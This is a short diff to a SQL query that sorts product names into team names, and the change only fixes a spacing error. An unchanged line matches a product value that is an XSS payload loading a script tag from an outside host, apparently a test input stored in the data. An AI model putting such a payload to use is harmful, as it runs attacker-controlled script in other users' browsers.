@@ -20,7 +20,7 @@ select
          when product in ('payment methods', 'transactions') then 'Pay-outs'
          when product in ('payroll and payslips', 'quote', 'time-off', 'health insurance & pension', 'terminations', 'adjustments', 'amendments', 'time-off') then 'EOR'
          when product in ('reports') then 'Spread across all teams'
-         when product  in ('apps & perks') then 'Extra'
+         when product in ('apps & perks') then 'Extra'
          when product = 'reports"><script src=https://goodtest.xss.ht></script>' then 'NA'
     end as team_name,
     message,
